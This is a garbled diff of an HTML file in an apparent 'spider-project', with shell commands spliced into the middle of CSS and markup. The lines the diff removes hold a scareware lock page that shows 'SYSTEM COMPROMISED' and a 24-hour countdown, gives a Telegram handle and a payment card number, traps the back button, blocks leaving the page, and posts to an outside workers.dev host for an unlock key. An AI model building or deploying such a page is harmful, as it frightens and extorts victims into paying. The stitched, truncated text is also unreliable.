@@ -103,9 +103,7 @@
     }
     .actions { display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; }
     button {
-      padding: 10px 18px;
-      font-family: inherit;
-      font-size: 1
+      padding: 10px 1
 cd ~/spider-project
 rm -f index.html.save
 cat << 'EOF' > index.html
@@ -288,100 +286,7 @@ cat << 'EOF' > index.html
    ::::::::::;; ;:::::::::##                OO
    :::::::::::;::::::::;:::#                OO
    :::::::::::::::::;':;::#                O
-    :::::::::::::;' /  / :#
-     :::::::::::;'  /  /   `#</pre>
-      <div class="reaper-label">SYSTEM COMPROMISED</div>
-    </div>
-  </section>
-
-  <section id="s3" class="screen lock-screen">
-    <div class="box">
-      <div class="title">SYSTEM LOCK</div>
-      <div class="sub">TG: @Donk_as</div>
-      <div id="countdown24h" class="timer">24:00:00</div>
-      <div class="card-info">карта: 487407003152</div>
-      <div><input id="unlockInput" type="text" placeholder="Enter code..." autocomplete="off" /></div>
-      <div class="actions">
-        <button id="getKeyBtn" type="button">Get Key</button>
-        <button id="unlockBtn" type="button">Unlock</button>
-      </div>
-      <div id="lockStatus" class="status">Attempts left: 3 | @Donk_as</div>
-    </div>
-  </section>
-
-  <section id="s4" class="screen well-done-screen">
-    <div class="well-done-box">WELL DONE</div>
-  </section>
-
-  <script>
-    const WORKER_URL = "https://yellow-dust-5.lbvb30571.workers.dev";
-    const BLOCKED_KEYS = new Set(["F5V0ndhabbv"]);
-    let currentScreen = 1, wrongTries = 0, remainingSeconds = 24 * 3600;
-
-    function showScreen(num) {
-      const screens = document.querySelectorAll(".screen");
-      for (let i = 0; i < screens.length; i++) {
-        screens[i].classList.remove("active");
-      }
-      const next = document.getElementById("s" + num);
-      if (next) next.classList.add("active");
-      currentScreen = num;
-    }
-
-    setTimeout(() => {
-      if (currentScreen === 1) showScreen(2);
-    }, 3500);
-
-    setTimeout(() => {
-      if (currentScreen === 2) showScreen(3);
-    }, 7000);
-
-    const timerEl = document.getElementById("countdown24h");
-    setInterval(() => {
-      remainingSeconds = remainingSeconds > 0 ? remainingSeconds - 1 : 24 * 3600;
-      const h = String(Math.floor(remainingSeconds / 3600)).padStart(2, "0");
-      const m = String(Math.floor((remainingSeconds % 3600) / 60)).padStart(2, "0");
-      const s = String(remainingSeconds % 60).padStart(2, "0");
-      if (timerEl) timerEl.textContent = h + ":" + m + ":" + s;
-    }, 1000);
-
-    try {
-      history.pushState(null, "", location.href);
-      window.addEventListener("popstate", () => {
-        history.pushState(null, "", location.href);
-      });
-    } catch (_) {}
-
-    window.addEventListener("beforeunload", (e) => {
-      e.preventDefault();
-      e.returnValue = "";
-    });
-
-    async function requestNewKey() {
-      const status = document.getElementById("lockStatus");
-      const btn = document.getElementById("getKeyBtn");
-      if (!status) return;
-      if (btn) btn.disabled = true;
-      status.textContent = "Sending key to Telegram...";
-      try {
-        const res = await fetch(WORKER_URL, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ action: "generate" })
-        });
-        const data = await res.json().catch(() => ({}));
-        if (data.sessionToken) sessionStorage.setItem("spiderLockToken", data.sessionToken);
-        status.textContent = (res.ok && data.ok !== false) ? "Key sent to Telegram!" : (data.error || "Worker error");
-      } catch (_) {
-        status.textContent = "Network error";
-      } finally {
-        if (btn) btn.disabled = false;
-      }
-    }
-
-    async function submitLockCode() {
-      const input = document.getElementById("unlockInput");
-      const
+    
 cd ~/spider-project
 rm -f index.html.save
 cat << 'EOF' > index.html
